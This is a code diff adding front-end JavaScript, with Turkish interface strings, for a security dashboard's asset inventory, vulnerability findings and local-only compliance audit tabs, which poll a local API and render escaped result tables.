+const nessusTab=document.querySelector('[data-tab="nessus"]');
+if(nessusTab) nessusTab.addEventListener('click',()=>window.loadNessusStatus?.());
+
+// ── ASSETS / ASSET INVENTORY (GERÇEK GÖZLEMLER) ──────────────────────────────
+let currentAssetsTask=null;
+
+window.loadAssets = async function() {
+  const [status, snap] = await Promise.all([
+    api('/api/assets/status'), api('/api/assets')
+  ]);
+  if(status) renderJson('assets-status',status);
+  if(snap) renderAssetsSnapshot(snap);
+};
+
+function renderAssetsSnapshot(snap) {
+  if(!snap) return;
+  renderJson('assets-results',snap);
+  const c=snap.counts||{};
+  setText('assets-summary',`varlık=${snap.total||0} | MAC=${c.with_mac||0} | hostname=${c.with_hostname||0} | OS=${c.with_os||0} | açık port=${c.total_open_ports||0}`);
+  setText('assets-count',String(snap.total||0));
+  const tb=$('assets-tbody');
+  if(!tb) return;
+  const rows=(snap.assets||[]).map(a=>{
+    const ports=(a.open_ports||[]).map(p=>`${p.port}${p.service?'('+esc(p.service)+')':''}`).join(', ')||'--';
+    const os=a.os?.name||'--';
+    const src=(a.sources||[]).join(', ')||'--';
+    const mac=a.mac||'--';
+    const vendor=a.vendor||'--';
+    const host=a.hostname||'--';
+    return `<tr><td>${esc(a.ip)}</td><td>${esc(mac)}</td><td>${esc(vendor)}</td><td>${esc(host)}</td><td>${esc(os)}</td><td>${esc(ports)}</td><td>${esc(src)}</td></tr>`;
+  });
+  tb.innerHTML=rows.length?rows.join(''):'<tr><td colspan="7" class="dim" style="text-align:center;padding:30px">Gözlemlenmiş varlık yok</td></tr>';
+}
+
+window.refreshAssets = async function() {
+  if(currentAssetsTask) { clog('assets','Aktif envanter yenileme var','warn'); return; }
+  btn('assets-refresh-btn',true); stopBtn('assets-stop-btn',false);
+  setText('assets-stage','queued'); setProgress('assets-progress',5);
+  setText('assets-steps','--');
+  const d=await api('/api/assets/refresh',{method:'POST'});
+  if(!d?.task_id) {
+    btn('assets-refresh-btn',false); stopBtn('assets-stop-btn',true);
+    setText('assets-stage','error');
+    renderJson('assets-results',d||{error:'api_unavailable'});
+    return;
+  }
+  currentAssetsTask=d.task_id;
+  activeTasks[d.task_id]={tool:'assets',target:'local_network'}; refreshTaskCount();
+  clog('assets','Gerçek ağ keşfi/envanter yenilemesi başladı','info');
+  pollAssets(d.task_id);
+};
+
+function pollAssets(id) {
+  const iv=setInterval(async()=>{
+    const d=await api('/api/assets/status/'+encodeURIComponent(id));
+    if(!d) return;
+    if((d.steps||[]).length) {
+      setText('assets-steps',d.steps.map(s=>`${s.stage||''} ${s.status||''} ${s.detail||''}`).join('\n'));
+    }
+    if(d.status==='running') {
+      const last=(d.steps||[]).slice(-1)[0];
+      if(last) setText('assets-stage',last.stage+': '+last.status);
+      return;
+    }
+    clearInterval(iv);
+    renderJson('assets-results',d);
+    if(d.snapshot) renderAssetsSnapshot(d.snapshot);
+    assetsIdle();
+  },1000);
+}
+
+function assetsIdle() {
+  currentAssetsTask=null;
+  btn('assets-refresh-btn',false); stopBtn('assets-stop-btn',true);
+}
+
+window.stopAssets = async function() {
+  if(!currentAssetsTask) { clog('assets','Aktif envanter işi yok','warn'); return; }
+  await api('/api/assets/cancel/'+encodeURIComponent(currentAssetsTask),{method:'POST'});
+  clog('assets','Envanter yenileme iptali istendi','warn');
+};
+
+function handleAssetsProgress(d) {
+  if(!d || d.task_id!==currentAssetsTask) return;
+  if(d.progress!=null) setProgress('assets-progress',d.progress);
+  if(d.stage) setText('assets-stage',d.stage);
+}
+function handleAssetsComplete(d) {
+  if(!d || d.task_id!==currentAssetsTask) return;
+  setProgress('assets-progress',100);
+  renderJson('assets-results',d);
+  if(d.snapshot) renderAssetsSnapshot(d.snapshot);
+  clog('assets',`Envanter tamamlandı — ${d.assets_total||0} varlık`,'ok');
+  assetsIdle();
+}
+function handleAssetsCancelled(d) {
+  if(!d || d.task_id!==currentAssetsTask) return;
+  setText('assets-stage','cancelled');
+  clog('assets','Envanter yenileme iptal edildi','warn');
+  assetsIdle();
+}
+function handleAssetsError(d) {
+  if(!d || d.task_id!==currentAssetsTask) return;
+  setText('assets-stage','error');
+  renderJson('assets-results',d);
+  clog('assets',`Envanter hatası: ${d.error||'unknown'}`,'err');
+  assetsIdle();
+}
+
+const assetsTab=document.querySelector('[data-tab="assets"]');
+if(assetsTab) assetsTab.addEventListener('click',()=>window.loadAssets?.());
+
+// ── FINDINGS / VULNERABILITIES (GERÇEK MOTOR ÇIKTILARI) ───────────────────────
+let currentFindingsSnapshot=null;
+
+function findingSeverityTag(sev) {
+  const s=String(sev||'info').toLowerCase();
+  const cls = (s==='critical'||s==='high') ? 'tdanger' : (s==='medium' ? 'twarn' : (s==='low' ? 'tlan' : 'tgw'));
+  return `<span class="tag ${cls}">${esc(s)}</span>`;
+}
+
+window.loadFindings = async function() {
+  const [status, snap] = await Promise.all([
+    api('/api/findings/status'), api('/api/findings')
+  ]);
+  if(status) renderJson('findings-status',status);
+  if(snap) {
+    currentFindingsSnapshot=snap;
+    renderJson('findings-raw',snap);
+    setText('findings-results',snap.note||'Yalnızca gerçek motor çıktıları gösterilir.');
+    const c=snap.counts||{};
+    setText('findings-summary',`toplam=${snap.total||0} | critical=${c.critical||0} | high=${c.high||0} | medium=${c.medium||0} | low=${c.low||0} | info=${c.info||0} | verified=${c.verified||0} | CVE=${c.cve_linked||0}`);
+    const sel=$('findings-source');
+    if(sel) {
+      const prev=sel.value;
+      const srcs=Object.keys(snap.by_source||{}).sort();
+      sel.innerHTML='<option value="">Tümü</option>'+srcs.map(s=>`<option value="${esc(s)}">${esc(s)}</option>`).join('');
+      sel.value=srcs.includes(prev)?prev:'';
+    }
+    window.renderFindingsTable();
+  }
+};
+
+window.renderFindingsTable = function() {
+  const snap=currentFindingsSnapshot;
+  const tb=$('findings-tbody');
+  if(!snap || !tb) return;
+  const sevFilter=($('findings-severity')||{}).value||'';
+  const srcFilter=($('findings-source')||{}).value||'';
+  const rows=(snap.findings||[]).filter(f=>{
+    if(sevFilter && f.severity!==sevFilter) return false;
+    if(srcFilter && !(f.sources||[]).includes(srcFilter)) return false;
+    return true;
+  });
+  setText('findings-count',String(rows.length));
+  const html=rows.map(f=>{
+    const port=f.port ? String(f.port) : '--';
+    const svc=f.service ? ` (${esc(f.service)})` : '';
+    const cve=f.cve ? esc(f.cve) : '--';
+    const src=(f.sources||[]).join(', ')||'--';
+    const verify=f.verified ? '<span class="tag tlan">verified</span>' : '<span class="tag tgw">unverified</span>';
+    const title=`<span title="${esc(f.verification||'kaynak doğrulama bildirmedi')}">${esc(f.title)}</span>`;
+    return `<tr><td>${findingSeverityTag(f.severity)}</td><td>${title}</td><td>${esc(f.target)}</td><td>${esc(port+svc)}</td><td>${cve}</td><td>${esc(src)}</td><td>${verify}</td></tr>`;
+  });
+  tb.innerHTML=html.length?html.join(''):'<tr><td colspan="7" class="dim" style="text-align:center;padding:30px">Filtreye uyan gerçek bulgu yok</td></tr>';
+};
+
+window.refreshFindings = async function() {
+  btn('findings-refresh-btn',true);
+  try {
+    await window.loadFindings();
+    clog('findings',`Bulgular yeniden yüklendi — ${currentFindingsSnapshot?.total||0} kayıt`,'ok');
+  } catch(e) {
+    clog('findings',`Yükleme hatası: ${e?.message||e}`,'err');
+  } finally {
+    btn('findings-refresh-btn',false);
+  }
+};
+
+const findingsTab=document.querySelector('[data-tab="findings"]');
+if(findingsTab) findingsTab.addEventListener('click',()=>window.loadFindings?.());
+
+// ── COMPLIANCE / PATCH AUDIT (YEREL, SALT-OKUNUR) ─────────────────────────────
+let currentComplianceTask=null;
+let currentComplianceData=null;
+let complianceStatusData=null;
+
+function isLocalComplianceTarget(value) {
+  const v=String(value||'').trim().toLowerCase();
+  if(v==='localhost'||v==='::1') return true;
+  const m=v.match(/^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})$/);
+  if(!m) return false;
+  const o=m.slice(1).map(Number);
+  if(o.some(x=>x>255)) return false;
+  if(o[0]===127) return true;
+  if(o[0]===10) return true;
+  if(o[0]===172 && o[1]>=16 && o[1]<=31) return true;
+  if(o[0]===192 && o[1]===168) return true;
+  if(o[0]===169 && o[1]===254) return true;
+  return false;
+}
+
+function ensureLocalComplianceTarget() {
+  const input=$('compliance-target');
+  if(!input) return;
+  if(!isLocalComplianceTarget(input.value)) {
+    input.value='127.0.0.1';
+    clog('compliance','Uzak hedef yerel denetim için kullanılamaz; hedef 127.0.0.1 yapıldı','warn');
+  }
+}
+
+window.loadComplianceStatus = async function() {
+  ensureLocalComplianceTarget();
+  const d=await api('/api/compliance/status');
+  if(!d) return;
+  complianceStatusData=d;
+  renderJson('compliance-status',d);
+  const sel=$('compliance-profile');
+  if(sel) {
+    const prev=sel.value||'auto';
+    const profiles=d.profiles||[];
+    sel.innerHTML=profiles.map(p=>`<option value="${esc(p.id)}">${esc(p.id)} — ${esc(p.description)}</option>`).join('');
+    sel.value=profiles.some(p=>p.id===prev)?prev:'auto';
+  }
+  window.updateComplianceInfo?.();
+};
+
+window.updateComplianceInfo = function() {
+  const sel=$('compliance-profile'); const info=$('compliance-info');
+  if(!sel||!info) return;
+  const p=(complianceStatusData?.profiles||[]).find(x=>x.id===sel.value);
+  setText('compliance-info',p?`${p.id}: ${p.description}`:'--');
+};
+
+function complianceStatusTag(s) {
+  const v=String(s||'unknown');
+  const cls=(v==='pass')?'tlan':(v==='fail')?'tdanger':(v==='unknown')?'twarn':'tgw';
+  const label=(v==='not_applicable')?'n/a':v;
+  return `<span class="tag ${cls}">${esc(label)}</span>`;
+}
+
+window.renderComplianceTable = function() {
+  const tb=$('compliance-tbody');
+  if(!tb) return;
+  const filter=($('compliance-filter')||{}).value||'';
+  const rows=(currentComplianceData?.checks||[]).filter(c=>!filter||c.status===filter);
+  setText('compliance-count',String(rows.length));
+  const html=rows.map(c=>{
+    const detail=`<span title="${esc(c.detail||'')}">${esc(c.detail||'--')}</span>`;
+    const ev=`<span title="${esc(c.command||'')}">${esc(c.evidence||'--')}</span>`;
+    return `<tr><td>${esc(c.title)}<div class="dim">${esc(c.id)}</div></td><td>${complianceStatusTag(c.status)}</td><td>${esc(c.severity)}</td><td>${detail}</td><td>${ev}</td><td>${esc(c.source||'--')}</td></tr>`;
+  });
+  tb.innerHTML=html.length?html.join(''):'<tr><td colspan="6" class="dim" style="text-align:center;padding:30px">Filtreye uyan kontrol yok</td></tr>';
+};
+
+function renderComplianceResult(d) {
+  if(!d) return;
+  currentComplianceData=d;
+  renderJson('compliance-results',d);
+  const c=d.counts||{};
+  setText('compliance-summary',`overall=${d.overall||'--'} | pass=${c.pass||0} | fail=${c.fail||0} | info=${c.info||0} | unknown=${c.unknown||0} | n/a=${c.not_applicable||0} | platform=${d.platform||'--'} | remote_credentialed=${d.remote_credentialed===true}`);
+  window.renderComplianceTable();
+}
+
+window.startCompliance = async function() {
+  if(currentComplianceTask) {
+    const old=await api('/api/compliance/status/'+encodeURIComponent(currentComplianceTask));
+    if(old && old.status && old.status!=='running') {
+      complianceIdle();
+    } else {
+      setText('compliance-stage',`Aktif denetim var: ${currentComplianceTask}`);
+      btn('compliance-start-btn',true); stopBtn('compliance-stop-btn',false);
+      clog('compliance','Aktif denetim var; önce Stop veya tamamlanmasını bekleyin','warn');
+      return;
+    }
+  }
+  let target=(($('compliance-target')||{}).value||'127.0.0.1').trim();
+  const profile=($('compliance-profile')||{}).value||'auto';
+  if(!isLocalComplianceTarget(target)) {
+    const original=target;
+    target='127.0.0.1';
+    const input=$('compliance-target'); if(input) input.value=target;
+    clog('compliance',`Uzak hedef ${original} yerel denetimde kullanılamaz; 127.0.0.1 ile çalıştırılıyor`,'warn');
+  }
+  btn('compliance-start-btn',true); stopBtn('compliance-stop-btn',false);
+  setText('compliance-stage','queued'); setProgress('compliance-progress',5);
+  setText('compliance-steps','--');
+  const d=await api('/api/compliance/scan',{method:'POST',body:{target,profile}});
+  if(!d?.task_id) {
+    btn('compliance-start-btn',false); stopBtn('compliance-stop-btn',true);
+    setText('compliance-stage','error');
+    renderJson('compliance-results',d||{error:'api_unavailable'});
+    return;
+  }
+  currentComplianceTask=d.task_id;
+  activeTasks[d.task_id]={tool:'compliance',target:target}; refreshTaskCount();
+  clog('compliance',`Yerel denetim başladı — ${profile} / ${target}`,'info');
+  pollCompliance(d.task_id);
+};
+
+function pollCompliance(id) {
+  const iv=setInterval(async()=>{
+    const d=await api('/api/compliance/status/'+encodeURIComponent(id));
+    if(!d) return;
+    if((d.steps||[]).length) {
+      setText('compliance-steps',d.steps.map(s=>`${s.stage||''} ${s.progress||0}% ${s.detail||''}`).join('\n'));
+    }
+    if(d.status==='running') {
+      const last=(d.steps||[]).slice(-1)[0];
+      if(last) setText('compliance-stage',`${last.stage}: ${last.detail}`);
+      return;
+    }
+    clearInterval(iv);
+    if(currentComplianceTask!==id) return;
+    renderComplianceResult(d);
+    if(d.status==='completed') clog('compliance',`Denetim tamamlandı — ${d.overall||'--'}`,'ok');
+    if(d.status==='cancelled') clog('compliance','Denetim iptal edildi','warn');
+    if(d.status==='error') clog('compliance',`Denetim hatası: ${d.error||'unknown'}`,'err');
+    complianceIdle();
+  },1000);
+}
+
+function complianceIdle() {
+  currentComplianceTask=null;
+  btn('compliance-start-btn',false); stopBtn('compliance-stop-btn',true);
+}
+
+window.stopCompliance = async function() {
+  if(!currentComplianceTask) { clog('compliance','Aktif denetim yok','warn'); return; }
+  await api('/api/compliance/cancel/'+encodeURIComponent(currentComplianceTask),{method:'POST'});
+  clog('compliance','Denetim iptali istendi','warn');
+};
+
+function handleComplianceProgress(d) {
+  if(!d || d.task_id!==currentComplianceTask) return;
+  if(d.progress!=null) setProgress('compliance-progress',d.progress);
+  if(d.stage) setText('compliance-stage',d.stage);
+}
+function handleComplianceComplete(d) {
+  if(!d || d.task_id!==currentComplianceTask) return;
+  setProgress('compliance-progress',100);
+  renderComplianceResult(d);
+  clog('compliance',`Denetim tamamlandı — ${d.overall||'--'}`,'ok');
+  complianceIdle();
+}
+function handleComplianceCancelled(d) {
+  if(!d || d.task_id!==currentComplianceTask) return;
+  setText('compliance-stage','cancelled');
+  clog('compliance','Denetim iptali alındı','warn');
+  if(d.checks) { renderComplianceResult(d); complianceIdle(); }
+}
+function handleComplianceError(d) {
+  if(!d || d.task_id!==currentComplianceTask) return;
+  setText('compliance-stage','error');
+  renderComplianceResult(d);
+  clog('compliance',`Denetim hatası: ${d.error||'unknown'}`,'err');
+  complianceIdle();
+}
+
+const complianceTab=document.querySelector('[data-tab="compliance"]');
+if(complianceTab) complianceTab.addEventListener('click',()=>window.loadComplianceStatus?.());
+window.addEventListener('pageshow',()=>window.loadComplianceStatus?.());
+
